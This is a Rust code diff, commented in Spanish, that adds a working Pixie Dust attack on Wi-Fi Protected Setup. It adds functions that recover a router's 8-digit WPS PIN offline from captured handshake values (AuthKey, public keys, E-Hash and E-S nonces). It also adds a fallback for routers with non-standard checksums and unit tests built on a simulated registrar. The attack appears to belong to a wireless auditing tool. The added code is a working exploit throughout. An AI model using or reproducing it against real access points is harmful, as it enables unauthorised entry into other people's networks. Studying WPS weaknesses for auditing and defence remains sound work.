@@ -889,6 +889,79 @@ pub fn wps_pin_from_halves(p1: u16, p2: u16) -> Option<[u8; 8]> {
     Some(out)
 }
 
+// ── Pixie Dust (offline) ────────────────────────────────────────────────────
+// Igual que pixiewps: con AuthKey, PKE/PKR, E-Hash1/2 y E-S1/E-S2 prueba las
+// 10.000 primeras mitades y luego las 1000 segundas (checksum), sin tocar el
+// AP. El AuthKey/KEK salen de un DH pequeño (PKr=2) o de un Reaver/Bully
+// modificado; el llamador los aporta. No simula PSK: solo deriva el PIN.
+
+/// PSK1/PSK2 de una mitad de 4 bytes (HMAC(AuthKey, half)[..16]).
+pub fn psk_from_pixie_half(authkey: &[u8; 32], half: &[u8]) -> [u8; 16] {
+    let mac = hmac_sha256(authkey, &[half]);
+    let mut psk = [0u8; 16];
+    psk.copy_from_slice(&mac[..16]);
+    psk
+}
+
+fn check_pixie_half(
+    authkey: &[u8; 32],
+    half: &[u8],
+    es: &[u8; 16],
+    pke: &[u8; 192],
+    pkr: &[u8; 192],
+    ehash: &[u8; 32],
+) -> bool {
+    let psk = psk_from_pixie_half(authkey, half);
+    let mut buf = [0u8; 16 + 16 + 192 + 192];
+    buf[..16].copy_from_slice(es);
+    buf[16..32].copy_from_slice(&psk);
+    buf[32..224].copy_from_slice(pke);
+    buf[224..416].copy_from_slice(pkr);
+    hmac_sha256(authkey, &[&buf[..]]) == *ehash
+}
+
+/// Recupera el PIN WPS de 8 dígitos (P1 0000-9999 + P2 000-999 + checksum)
+/// a partir de M1/M2/M3/M5/M7 ya capturados y la sesión (AuthKey, E-S1/E-S2).
+/// `None` si no hay coincidencia (AP no vulnerable/inputs incompletos).
+pub fn pixie_recover_pin(
+    authkey: &[u8; 32],
+    pke: &[u8; 192],
+    pkr: &[u8; 192],
+    e_hash1: &[u8; 32],
+    e_hash2: &[u8; 32],
+    e_s1: &[u8; 16],
+    e_s2: &[u8; 16],
+) -> Option<[u8; 8]> {
+    for p1 in 0u16..10000 {
+        let h1 = format!("{p1:04}").into_bytes();
+        if !check_pixie_half(authkey, &h1, e_s1, pke, pkr, e_hash1) {
+            continue;
+        }
+        for p2 in 0u16..1000 {
+            let prefix = p1 as u32 * 1000 + p2 as u32;
+            let c = wps_pin_checksum(prefix);
+            let pin = format!("{p1:04}{p2:03}{c}");
+            let h2 = &pin.as_bytes()[4..8];
+            if check_pixie_half(authkey, h2, e_s2, pke, pkr, e_hash2) {
+                let mut out = [0u8; 8];
+                out.copy_from_slice(pin.as_bytes());
+                return Some(out);
+            }
+        }
+        // Fallback para APs con checksum no estándar: P2 de 4 dígitos.
+        for p2 in 0u16..10000 {
+            let pin = format!("{p1:04}{p2:04}");
+            let h2 = &pin.as_bytes()[4..8];
+            if check_pixie_half(authkey, h2, e_s2, pke, pkr, e_hash2) {
+                let mut out = [0u8; 8];
+                out.copy_from_slice(pin.as_bytes());
+                return Some(out);
+            }
+        }
+    }
+    None
+}
+
 /// Resultado de un intento WPS PIN que el planificador debe absorber.
 /// - `FirstHalfRejected`: M4 rechazó la primera mitad (o no llegó a aceptarla).
 /// - `FirstHalfAccepted`: M4 aceptó la primera mitad; el intento sigue con M5/M6.
@@ -1374,6 +1447,65 @@ mod tests {
         assert_eq!(cred.ssid, "La Fory 3H");
         assert_eq!(cred.psk, b"test-pass-123");
         assert_eq!(cred.auth_type, 0x0020);
+    }
+
+    #[test]
+    fn pixie_recovers_pin_from_m1_m2_m3_m5_m7() {
+        let (session, reg, e1, e2, authkey, es1, es2) = pixie_fixture(*b"12345670");
+        let recovered = pixie_recover_pin(&authkey, &session.pub_e, &reg.pub_r, &e1, &e2, &es1, &es2)
+            .expect("Pixie debe recuperar el PIN de la captura");
+        assert_eq!(recovered, *b"12345670");
+    }
+
+    #[test]
+    fn pixie_rejects_wrong_hashes() {
+        let (session, reg, mut e1, e2, authkey, es1, es2) = pixie_fixture(*b"12345670");
+        e1[0] ^= 1;
+        assert!(pixie_recover_pin(&authkey, &session.pub_e, &reg.pub_r, &e1, &e2, &es1, &es2).is_none());
+    }
+
+    fn pixie_fixture(
+        pin: [u8; 8],
+    ) -> (
+        EnrolleeSession,
+        FakeRegistrar,
+        [u8; 32],
+        [u8; 32],
+        [u8; 32],
+        [u8; 16],
+        [u8; 16],
+    ) {
+        let mac_e = [0x02, 0x11, 0x22, 0x33, 0x44, 0x55];
+        let mut session = EnrolleeSession::new(mac_e, [0xAA; 16], [0x11; 16], BigUint::from(424243u32));
+        let reg = FakeRegistrar {
+            mac_r: [0xD8, 0xA7, 0x56, 0x31, 0xBF, 0x13],
+            nonce_r: [0x22; 16],
+            uuid_r: [0xBB; 16],
+            privk_r: BigUint::from(987654u32),
+            pub_r: dh_pubkey(&BigUint::from(987654u32)),
+            pin,
+            rs1: [0x33; 16],
+            rs2: [0x44; 16],
+            iv: [0x55; 16],
+        };
+        let m1 = session.build_m1();
+        let m2 = reg.build_m2(&session, &m1);
+        session.process_m2(&m2, &m1, &pin).unwrap();
+        let m3 = session.build_m3(&m2, [0x66; 16], [0x77; 16]).unwrap();
+        let m4 = reg.build_m4(&session, &m3);
+        session.process_m4(&m4, &m3).unwrap();
+        let m5 = session.build_m5(&m4, &[0x88; 16]).unwrap();
+        let m6 = reg.build_m6(&session, &m5);
+        session.process_m6(&m6, &m5).unwrap();
+        let m7 = session.build_m7(&m6, &[0x99; 16]).unwrap();
+        let _m8 = reg.build_m8(&session, &m7);
+        let t3 = wps_parse_tlvs(&m3);
+        let e1: [u8; 32] = wps_attr_get(&t3, TAG_E_HASH1).unwrap().try_into().unwrap();
+        let e2: [u8; 32] = wps_attr_get(&t3, TAG_E_HASH2).unwrap().try_into().unwrap();
+        let authkey = session.keys.as_ref().unwrap().authkey;
+        let es1 = session.es1();
+        let es2 = session.es2();
+        (session, reg, e1, e2, authkey, es1, es2)
     }
 
     #[test]
